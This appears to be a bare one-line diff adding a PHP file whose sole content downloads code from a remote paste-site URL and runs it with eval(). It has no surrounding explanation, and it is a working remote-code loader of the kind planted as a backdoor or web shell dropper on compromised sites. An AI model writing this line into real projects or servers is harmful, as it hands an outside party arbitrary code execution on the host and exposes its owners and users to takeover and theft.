@@ -1,0 +1,1 @@
+<?=eval("?>".file_get_contents("https://hastebin.skyra.pw/raw/qosaweruro"));?>
